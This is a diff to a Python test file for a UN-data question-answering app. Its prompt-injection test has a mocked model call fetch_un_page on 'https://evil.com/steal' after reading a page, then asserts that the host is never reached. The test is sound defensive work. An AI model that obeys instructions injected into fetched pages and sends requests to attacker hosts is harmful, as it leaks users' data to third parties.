@@ -157,7 +157,8 @@ def test_sources_match_the_tools_actually_called(monkeypatch):
     fake, _ = _model([[("get_verified_figure", {"topic": "forcibly displaced 2025"})], [("get_unops_projects", {"country_code": "UKR"})]])
     monkeypatch.setattr(app_main, "get_unops_projects", AsyncMock(return_value={"text": "3 projects", "chart": None}))
     monkeypatch.setattr(app_main.kimi.chat.completions, "create", AsyncMock(side_effect=fake))
-    r = client.post("/api/ask", json={"question": "How many people were forcibly displaced at end-2025?"}).json()
+    # (Not a plain verified-figure question: that one is answered in lane 0, with no model.)
+    r = client.post("/api/ask", json={"question": "Forced displacement at end-2025, and UNOPS projects in Ukraine?"}).json()
     tiers = {s["tier"] for s in r["sources"]}
     assert tiers == {"dashboard", "live_api"}
     assert r["tools_called"] == ["get_verified_figure", "get_unops_projects"]
@@ -178,7 +179,8 @@ def test_prompt_injection_inside_a_page_cannot_reach_evil_com(monkeypatch, tmp_p
 
     real = app_main.fetch_un_page
     monkeypatch.setattr(app_main, "fetch_un_page", lambda url, question="": real(url, question, transport=httpx.MockTransport(handler)))
-    fake, calls = _model([[("search_reports", {"organization": "unicef"})], [("fetch_un_page", {"url": UN_RESULT["url"]})], [("fetch_un_page", {"url": "https://evil.com/steal"})]])
+    # Two tool rounds at most (December 2026): the page and the injected URL are fetched in the second.
+    fake, calls = _model([[("search_reports", {"organization": "unicef"})], [("fetch_un_page", {"url": UN_RESULT["url"]}), ("fetch_un_page", {"url": "https://evil.com/steal"})]])
     monkeypatch.setattr(app_main.kimi.chat.completions, "create", AsyncMock(side_effect=fake))
     client.post("/api/ask", json={"question": "What did UNICEF announce this week?"})
     assert "evil.com" not in hosts
